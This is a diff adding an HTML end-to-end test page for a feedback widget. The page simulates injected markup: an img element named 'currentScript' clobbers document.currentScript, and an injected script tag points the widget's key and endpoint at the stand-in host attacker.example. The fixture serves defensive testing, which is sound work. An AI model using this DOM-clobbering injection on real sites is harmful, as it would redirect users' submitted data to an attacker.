@@ -1,0 +1,33 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <title>CatchDev Feedback — a page with injected markup</title>
+  </head>
+  <body>
+    <h1>Feedback e2e harness</h1>
+    <!-- What someone who can inject markup, but not script, would add. The image's
+         name takes over document.currentScript; the second element is a script tag
+         that never runs but carries the widget's file name. -->
+    <img
+      name="currentScript"
+      data-key="attacker-key"
+      data-url="https://attacker.example"
+      alt=""
+    />
+    <div id="injected"></div>
+    <script>
+      document.getElementById('injected').innerHTML =
+        '<script src="https://attacker.example/feedback.iife.js" data-key="attacker-key" data-url="https://attacker.example"><\/script>';
+    </script>
+    <script
+      src="/feedback/dist/feedback.iife.js"
+      data-key="test-key"
+      data-url="http://localhost:3031"
+    ></script>
+    <script>
+      window.currentScriptIsTheImage =
+        document.currentScript instanceof HTMLImageElement;
+    </script>
+  </body>
+</html>
